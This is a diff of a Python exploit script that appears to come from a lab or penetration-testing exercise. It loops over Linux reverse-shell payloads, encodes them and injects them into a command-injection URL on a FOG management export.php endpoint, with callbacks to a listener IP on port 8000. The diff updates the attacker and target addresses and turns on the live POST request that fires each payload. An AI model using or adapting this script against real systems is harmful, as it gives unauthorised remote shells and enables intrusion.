@@ -1,13 +1,14 @@
 from constants.rev_shell_constants import *
 from constants.constants import LINE_SEPARATOR, DASH_SEPARATOR
 from utils.encoder import *
-
+from services.requester import send_post_request
+from temp.req import headers, data
 LINUX_REVSHELL_PAYLOADS = PAYLOADS["lin"]
 
-IP = "192.168.45.177"
+IP = "192.168.45.196"
 PORT = 8000
 
-_template_url= "http://192.168.235.195/fog/management/export.php?filename=$(<CMD_INJECTION>)&type=pdf"
+_template_url= "http://192.168.169.195/fog/management/export.php?filename=$(<CMD_INJECTION>)&type=pdf"
 
 def iterate_binaries():
     """Iterates over all available binaries provided by the PAYLOADS dictionary
@@ -66,6 +67,6 @@ def iterate_encodings(payload, shell):
                 encoded_payload = double_url_encode(base64_decode_command)
 
         url = _template_url.replace("<CMD_INJECTION>", encoded_payload)
-        # send_request(url)
+        send_post_request(url, headers, data)
 
     print(DASH_SEPARATOR)
